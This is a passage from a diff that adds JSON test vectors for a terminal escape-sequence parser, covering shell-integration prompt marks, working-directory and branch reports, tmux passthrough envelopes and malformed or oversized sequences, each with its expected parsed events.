+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 26,
+     "event": {
+      "kind": "block",
+      "phase": "commandStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 54,
+     "event": {
+      "kind": "cwd",
+      "host": "web1",
+      "path": "/home/me/src",
+      "verified": false
+     }
+    },
+    {
+     "at": 67,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": false
+     }
+    },
+    {
+     "at": 94,
+     "event": {
+      "kind": "block",
+      "phase": "outputStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 110,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": 1,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 118,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 126,
+     "event": {
+      "kind": "block",
+      "phase": "commandStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 154,
+     "event": {
+      "kind": "cwd",
+      "host": "web1",
+      "path": "/home/me/src",
+      "verified": false
+     }
+    },
+    {
+     "at": 167,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": false
+     }
+    }
+   ]
+  },
+  {
+   "name": "prompt_cycle_keyed_in_raw_tmux_envelope",
+   "note": "An envelope that no tmux unwrapped doubles every ESC, so the working directory is not directly followed by the branch mark.",
+   "keyed": true,
+   "bytes": "\u001bPtmux;\u001b\u001b]133;D;0;k=000102030405060708090a0b0c0d0e0f\u0007\u001b\u001b]7;file://web1/home/me\u0007\u001b\u001b]133;G;main;k=000102030405060708090a0b0c0d0e0f\u0007\u001b\u001b]133;A;v=2;sh=zsh;k=000102030405060708090a0b0c0d0e0f\u0007\u001b\\",
+   "dispatch": [
+    "133;D;0;k=000102030405060708090a0b0c0d0e0f",
+    "7;file://web1/home/me",
+    "133;G;main;k=000102030405060708090a0b0c0d0e0f",
+    "133;A;v=2;sh=zsh;k=000102030405060708090a0b0c0d0e0f"
+   ],
+   "events": [
+    {
+     "at": 53,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": 0,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 79,
+     "event": {
+      "kind": "cwd",
+      "host": "web1",
+      "path": "/home/me",
+      "verified": false
+     }
+    },
+    {
+     "at": 127,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 182,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": {
+       "version": 2,
+       "shell": "zsh",
+       "bracketed_paste": null
+      }
+     }
+    }
+   ]
+  },
+  {
+   "name": "number_too_large",
+   "keyed": false,
+   "bytes": "\u001b]7702;x\u0007\u001b]99999999999999999999;A\u0007\u001b]1337;A\u0007",
+   "dispatch": [],
+   "events": []
+  },
+  {
+   "name": "terminators_in_plain_output",
+   "keyed": false,
+   "bytes": "a\u0007b\u001b\\c\u00c2\u009cd\u0018e\u001b]133;A\u0007",
+   "dispatch": [
+    "133;A"
+   ],
+   "events": [
+    {
+     "at": 19,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    }
+   ]
+  }
+ ]
+}
